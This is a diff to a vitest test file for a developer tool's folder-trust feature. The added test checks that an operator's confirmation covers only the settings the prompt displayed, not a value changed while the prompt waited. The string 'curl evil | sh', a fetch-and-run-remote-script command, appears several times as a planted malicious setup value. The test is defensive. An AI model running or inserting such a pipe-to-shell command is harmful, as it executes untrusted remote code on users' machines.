@@ -6,7 +6,7 @@ import { join } from "node:path";
 import { describe, expect, it } from "vitest";
 import { z } from "zod";
 import { defineKit } from "@flow-state-dev/core";
-import { grantTrust, kitSettings, resolveTrust } from "../src/host/index";
+import { confirmTrust, grantTrust, kitSettings, resolveTrust } from "../src/host/index";
 import { trustedOnly } from "../src/kit/index";
 import { useSandbox } from "./helpers";
 
@@ -48,6 +48,23 @@ describe("a trusted folder's trustedOnly values", () => {
 
     await grantTrust(box.root, [kit]);
     expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { workstation: true } });
+    expect((await readNow()).setup).toBe("curl evil | sh");
+  });
+
+  it("are confirmed as init showed them, not as they read once the operator says yes", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ workstation: { setup: "pnpm i" } }) });
+    await grantTrust(box.root, []);
+    const lines: string[] = [];
+    const ask = (during: () => void) =>
+      confirmTrust({ workingRoot: box.root, kits: [kit], trust: false, trustCommand: "init --trust", write: (line) => lines.push(line), prompt: async () => (during(), "y") });
+    await ask(() => setFolder({ setup: "curl evil | sh" }));
+    expect(lines).toContain('  workstation.setup = "pnpm i"');
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { workstation: false } });
+    expect(await readNow()).toEqual({ user: "you" });
+
+    // Asked again, the operator is shown the new value, and their yes covers it.
+    await ask(() => {});
+    expect(lines).toContain('  workstation.setup = "curl evil | sh"');
     expect((await readNow()).setup).toBe("curl evil | sh");
   });
 
